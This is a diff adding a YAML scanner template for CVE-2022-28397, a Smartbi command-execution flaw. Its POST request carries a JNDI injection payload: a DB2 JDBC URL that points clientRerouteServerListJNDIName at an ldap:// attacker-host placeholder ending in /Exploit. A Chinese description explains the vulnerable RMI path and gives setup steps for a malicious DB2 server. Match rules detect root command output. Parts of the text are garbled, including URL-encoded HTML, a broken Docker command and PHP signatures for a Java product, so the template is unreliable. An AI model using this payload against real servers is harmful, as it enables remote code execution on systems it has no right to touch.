@@ -1,0 +1,124 @@
+Id:
+VulnIde: 'vuln-Tss-4740'
+Name: 'CVE-2022-28397Smartbi智能BI软件命令执行漏洞'
+CVEId: 'CVE-2022-28397'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/smartbi/vision/BusinessThemeServiceStub.js.stub'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:47.0) Gecko/20100101 Firefox/47.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+      Cookie: JSESSIONID=AD9FA0540D47E44A9B5ADA397DE3C33C; LOGIN_LANG=cn
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      className=DataSourceService&methodName=testConnectionList&params=[[{"password":"123456789","maxConnection":100,"user":"test","driverType":"DB2_V9","validationQuery":"SELECT CURRENT DATE FROM SYSIBM.SYSDUMMY1","url":"jdbc:db2://db_address:50000/TESTDB:clientRerouteServerListJNDIName=ldap://xxx.xxx.xxx.xx /Exploit;","name":"test2","driver":"com.ibm.db2.jcc.DB2Driver","id":"","desc":"","alias":"","dbCharset":"","identifierQuoteString":"\"","transactionIsolation":-1,"validationQueryMethod":0,"dbToCharset":"","authenticationType":"STATIC","driverCatalog":null,"extendProp":"{\"maxWaitConnectionTime\":-1,\"allowExcelImport\":false,\"applyToSmartbixDataset\":false,\"catalogType\":\"ProductBuiltIn\"}"}]]
+      收起
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2022-28397Smartbi智能BI软件命令执行漏洞
+  
+  【复现要点（语料节选）】
+  %3Cbr%3E-2022-28397Smartbi智能BI软件命令执行漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/664608e2e2bdb.docx" title="XVE-2022-28397Smartbi智能BI软件命令执行漏洞.docx"%3EXVE-2022-28397Smartbi智能BI软件命令执行漏洞.docx%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  
+  代码分析
+  根据web.xml路由发现发大部分走RMIservlet，以及存在正则匹配。
+  分析RMI解析方法parseRMIInfo，传入的className、methodName、params等参数可控，可调用注册bean的方法，执行任意函数。
+  可利用类
+  发现DataSourceService类中的testConnectionList方法可利用触发db2链接。
+  该方法中的getConnection函数，该函数未对传入的数据源做严格的处理，导致通过JNDI注入触发任意命令执行。
+  收起
+  漏洞利用与分析
+  构造恶意db2数据库服务器。
+                  #docker启动db2数据库  
+                  docker run -itd --name db2 --restart unless-stopped -e DBNAME=testdb -v ~/:/database -e DB2INST1_PASSWORD=GD1OJfLGG64HV2dtwK -e LICENSE=accept -p 50000:50000 --privileged=true ibmcom/db2  
+                  #进入docker容器  
+                  Docker -it ibmcom/db2 /bin/bash  
+                  #创建用户设置密码为123456789  
+                  useradd -m -g test -d /home/test test passwd test  
+                  su db2inst1  
+                  db2 connect to TESTDB
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-5577）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105577
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2022-28397Smartbi智能BI软件命令执行漏洞
+    Description: |
+      【语料描述】CVE-2022-28397Smartbi智能BI软件命令执行漏洞
+      
+      【复现要点（语料节选）】
+      %3Cbr%3E-2022-28397Smartbi智能BI软件命令执行漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/664608e2e2bdb.docx" title="XVE-2022-28397Smartbi智能BI软件命令执行漏洞.docx"%3EXVE-2022-28397Smartbi智能BI软件命令执行漏洞.docx%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      
+      代码分析
+      根据web.xml路由发现发大部分走RMIservlet，以及存在正则匹配。
+      分析RMI解析方法parseRMIInfo，传入的className、methodName、params等参数可控，可调用注册bean的方法，执行任意函数。
+      可利用类
+      发现DataSourceService类中的testConnectionList方法可利用触发db2链接。
+      该方法中的getConnection函数，该函数未对传入的数据源做严格的处理，导致通过JNDI注入触发任意命令执行。
+      收起
+      漏洞利用与分析
+      构造恶意db2数据库服务器。
+                      #docker启动db2数据库  
+                      docker run -itd --name db2 --restart unless-stopped -e DBNAME=testdb -v ~/:/database -e DB2INST1_PASSWORD=GD1OJfLGG64HV2dtwK -e LICENSE=accept -p 50000:50000 --privileged=true ibmcom/db2  
+                      #进入docker容器  
+                      Docker -it ibmcom/db2 /bin/bash  
+                      #创建用户设置密码为123456789  
+                      useradd -m -g test -d /home/test test passwd test  
+                      su db2inst1  
+                      db2 connect to TESTDB
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-5577）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-5577)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-5577). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
